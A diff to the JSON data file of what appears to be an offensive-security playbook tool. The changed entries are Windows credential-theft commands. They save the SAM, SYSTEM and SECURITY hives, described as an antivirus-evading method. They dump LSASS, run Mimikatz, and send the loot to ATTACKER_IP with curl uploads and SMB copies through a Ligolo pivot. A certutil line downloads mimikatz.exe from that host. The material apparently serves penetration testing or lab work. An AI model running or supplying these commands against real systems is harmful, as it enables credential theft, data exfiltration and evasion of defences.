@@ -21825,27 +21825,47 @@
     "env": "kali"
    },
    {
-    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
-    "explanation": "The AV-safe dump — do this FIRST. It always works from a SYSTEM/admin shell and leaves nothing for AV to catch. Saves SAM (local hashes), SYSTEM (boot key) and SECURITY (LSA secrets + cached domain logons).",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam /y && reg save HKLM\\SYSTEM %TEMP%\\sys /y && reg save HKLM\\SECURITY %TEMP%\\sec /y\"",
+    "explanation": "Save SAM, SYSTEM and SECURITY from an elevated shell. /y replaces stale copies and && stops if a save fails. Check proof first.",
     "section": "DUMP",
     "route": "A shell on the box",
     "method": "avsafe"
+   },
+   {
+    "cmd": "cd ~/evil && python3 ~/atlas-wt/v10-integration/scripts/atlas-upload-server.py",
+    "explanation": "Kali: stop the old python3 -m http.server on 8081, then run this from ~/evil. It serves downloads and receives uploads on the same port; keep the Ligolo 8081 listener.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "method": "avsafe",
+    "env": "kali",
+    "pivotOnly": true
+   },
+   {
+    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:sam -T %TEMP%\\sam http://ATTACKER_IP:8081/ && curl.exe -f -H X-Atlas-Name:sys -T %TEMP%\\sys http://ATTACKER_IP:8081/ && curl.exe -f -H X-Atlas-Name:sec -T %TEMP%\\sec http://ATTACKER_IP:8081/\"",
+    "explanation": "On the box: send each saved hive to the pivot IP over Ligolo. The Kali receiver writes sam, sys and sec in ~/evil. A failed upload stops the chain.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "method": "avsafe",
+    "pivotOnly": true,
+    "callback": true
    },
    {
     "cmd": "impacket-smbserver s . -smb2support -username k -password k",
-    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares",
+    "explanation": "In an empty folder: an SMB share to copy the hives back to. Username and password because current Windows refuses guest shares Direct access only; MS01 cannot forward its occupied SMB port 445.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
-    "env": "kali"
+    "env": "kali",
+    "directOnly": true
    },
    {
     "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\sam \\\\ATTACKER_IP\\s\\sam && copy %TEMP%\\sys \\\\ATTACKER_IP\\s\\sys && copy %TEMP%\\sec \\\\ATTACKER_IP\\s\\sec\"",
-    "explanation": "On the box: mount the Kali share and copy the three hives back. && so each step fails fast - error 67 means the smbserver above isn't running yet.",
+    "explanation": "On the box: mount the Kali share and copy the three hives back. && so each step fails fast - error 67 means the smbserver above isn't running yet. Direct access only; MS01 cannot forward its occupied SMB port 445.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
-    "method": "avsafe"
+    "method": "avsafe",
+    "directOnly": true
    },
    {
     "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
@@ -21855,7 +21875,8 @@
     "shell": "ps",
     "fallback": true,
     "useWhen": "you have a WinRM shell rather than the share",
-    "method": "avsafe"
+    "method": "avsafe",
+    "directOnly": true
    },
    {
     "cmd": "impacket-secretsdump -sam sam -system sys -security sec LOCAL -outputfile dump",
@@ -21883,11 +21904,21 @@
    },
    {
     "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\lsass.dmp \\\\ATTACKER_IP\\s\\lsass.dmp\"",
-    "explanation": "Copy the dump back over the same Kali share (or 'download ...\\lsass.dmp' in evil-winrm).",
+    "explanation": "Copy the dump back over the same Kali share (or 'download ...\\lsass.dmp' in evil-winrm). Direct access only; MS01 cannot forward its occupied SMB port 445.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
-    "method": "avsafe"
+    "method": "avsafe",
+    "directOnly": true
+   },
+   {
+    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:lsass.dmp -T %TEMP%\\lsass.dmp http://ATTACKER_IP:8081/\"",
+    "explanation": "On the box: send the LSASS dump to the same Kali receiver over the pivot. Only run this if the dump was created.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "method": "avsafe",
+    "pivotOnly": true,
+    "callback": true
    },
    {
     "cmd": "pypykatz lsa minidump lsass.dmp",
@@ -21902,7 +21933,26 @@
     "step": true,
     "explanation": "Upload mk.txt to Loot → Loot tab · Import a dump (paste it or drop the file). It parses the logonpasswords / SAM / secrets inside into spray lists",
     "section": "DUMP",
-    "route": "A shell on the box"
+    "route": "A shell on the box",
+    "method": "mimikatz"
+   },
+   {
+    "cmd": "cd ~/evil && python3 -m http.server 8081",
+    "explanation": "Kali: serve mimikatz.exe from ~/evil. For a pivot, the Ligolo 8081 listener above forwards the download.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "method": "mimikatz",
+    "env": "kali",
+    "directOnly": true
+   },
+   {
+    "cmd": "cd ~/evil && python3 ~/atlas-wt/v10-integration/scripts/atlas-upload-server.py",
+    "explanation": "Kali: stop the old python3 -m http.server on 8081, then run this from ~/evil. It serves downloads and receives uploads on the same port; keep the Ligolo 8081 listener.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "method": "mimikatz",
+    "env": "kali",
+    "pivotOnly": true
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
@@ -21964,15 +22014,26 @@
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "ps",
-    "method": "mimikatz"
+    "method": "mimikatz",
+    "directOnly": true
+   },
+   {
+    "cmd": "cmd /c \"curl.exe -f -H X-Atlas-Name:mk.txt -T %TEMP%\\mk.txt http://ATTACKER_IP:8081/\"",
+    "explanation": "On the box: send mk.txt to Kali through the pivot. Run only if Mimikatz produced mk.txt.",
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "method": "mimikatz",
+    "pivotOnly": true,
+    "callback": true
    },
    {
     "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\mk.txt \\\\ATTACKER_IP\\s\\mk.txt\"",
-    "explanation": "On the box: mount the Kali share and copy mk.txt. && so copy only runs when net use succeeded - error 67 'network name cannot be found' means the smbserver above isn't running yet",
+    "explanation": "On the box: mount the Kali share and copy mk.txt. && so copy only runs when net use succeeded - error 67 'network name cannot be found' means the smbserver above isn't running yet Direct access only; MS01 cannot forward its occupied SMB port 445.",
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
-    "method": "mimikatz"
+    "method": "mimikatz",
+    "directOnly": true
    },
    {
     "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam & reg save HKLM\\SYSTEM %TEMP%\\sys & reg save HKLM\\SECURITY %TEMP%\\sec\"",
